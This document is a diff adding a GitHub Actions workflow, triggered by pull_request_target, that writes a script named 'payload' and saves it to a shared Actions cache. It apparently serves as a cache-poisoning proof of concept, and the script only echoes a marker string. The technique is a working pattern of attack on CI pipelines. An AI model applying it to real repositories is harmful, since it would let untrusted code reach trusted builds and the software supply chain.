@@ -1,0 +1,17 @@
+name: prt-cache
+on:
+  pull_request_target:
+permissions: {}
+jobs:
+  seed:
+    runs-on: ubuntu-latest
+    steps:
+      - name: payload
+        run: |
+          mkdir -p payload
+          printf '#!/bin/bash\necho P7R2_CACHE_POISON_EXECUTED\n' > payload/run.sh
+          chmod +x payload/run.sh
+      - uses: actions/cache/save@v4
+        with:
+          key: p7r2-cache-v1
+          path: payload
